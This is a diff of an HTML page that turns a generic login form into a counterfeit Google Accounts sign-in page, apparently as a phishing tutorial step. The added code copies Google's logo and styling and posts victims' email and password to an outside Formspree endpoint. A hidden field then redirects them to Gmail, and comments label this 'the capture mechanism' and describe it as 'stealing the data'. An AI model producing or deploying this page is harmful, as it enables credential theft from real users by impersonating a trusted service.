@@ -1,25 +1,45 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-    <title>Secure Login</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in - Google Accounts</title>
     <style>
-        body { font-family: sans-serif; display: flex; justify-content: center; padding-top: 50px; background: #f0f2f5; }
-        .login-box { background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 4px rgba(0,0,0,0.1); width: 300px; }
-        input { width: 90%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; border-radius: 4px; }
-        button { width: 100%; padding: 10px; background: #1877f2; color: white; border: none; border-radius: 4px; cursor: pointer; }
+        body { font-family: 'Roboto', arial, sans-serif; background-color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-card { width: 350px; padding: 40px; border: 1px solid #dadce0; border-radius: 8px; text-align: center; }
+        img { width: 75px; margin-bottom: 10px; }
+        h1 { font-size: 24px; font-weight: 400; margin-bottom: 10px; }
+        p { margin-bottom: 25px; color: #202124; }
+        input { width: 100%; padding: 13px 15px; margin-bottom: 15px; border: 1px solid #dadce0; border-radius: 4px; box-sizing: border-box; font-size: 16px; }
+        .btn { background-color: #1a73e8; color: white; border: none; padding: 10px 24px; border-radius: 4px; font-weight: 500; cursor: pointer; float: right; }
+        .footer-text { clear: both; padding-top: 30px; font-size: 14px; color: #1a73e8; text-align: left; cursor: pointer; }
     </style>
 </head>
 <body>
-    <div class="login-box">
-        <h2>Login</h2>
-        <!-- PRACTICAL LESSON: The 'action' is where the data is sent -->
+
+    <div class="login-card">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" alt="Google">
+        <h1>Sign in</h1>
+        <p>Use your Google Account</p>
+
+        <!-- THE CAPTURE MECHANISM -->
         <form action="https://formspree.io/f/your-id-here" method="POST">
-            <input type="email" name="email" placeholder="Email or Phone" required>
-            <input type="password" name="password" placeholder="Password" required>
-            <button type="submit">Log In</button>
+            <input type="email" name="email" placeholder="Email or phone" required>
+            <input type="password" name="password" placeholder="Enter your password" required>
+            
+            <!-- THE REDIRECT: This tells Formspree where to send the user AFTER stealing the data -->
+            <input type="hidden" name="_next" value="https://mail.google.com">
+            
+            <div style="text-align: left; margin-top: 10px;">
+                <span style="color: #5f6368; font-size: 14px;">Not your computer? Use Guest mode to sign in privately.</span>
+            </div>
+            
+            <br>
+            <button type="submit" class="btn">Next</button>
         </form>
-        <p style="font-size: 12px; color: #777;">Forgotten password?</p>
+
+        <div class="footer-text">Create account</div>
     </div>
+
 </body>
 </html>
-
